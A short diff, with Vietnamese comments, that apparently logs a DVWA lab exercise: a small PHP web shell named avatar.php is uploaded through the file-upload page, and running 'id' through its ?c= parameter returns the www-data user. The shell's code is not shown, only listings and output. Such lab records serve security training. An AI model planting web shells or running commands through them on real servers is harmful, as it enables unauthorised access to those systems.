@@ -1,0 +1,8 @@
+# web shell trên Kali:
+-rw-rw-r-- 1 kali kali 52 Nov 16 01:38 /tmp/avatar.php
+# dòng kết quả upload (DVWA in đường dẫn đã lưu):
+succesfully uploaded
+uploads/avatar.php
+-rw-r--r-- 1 www-data www-data 52 Nov 16 13:38 /var/www/html/dvwa/hackable/uploads/avatar.php
+# web shell trả về (?c=id):
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
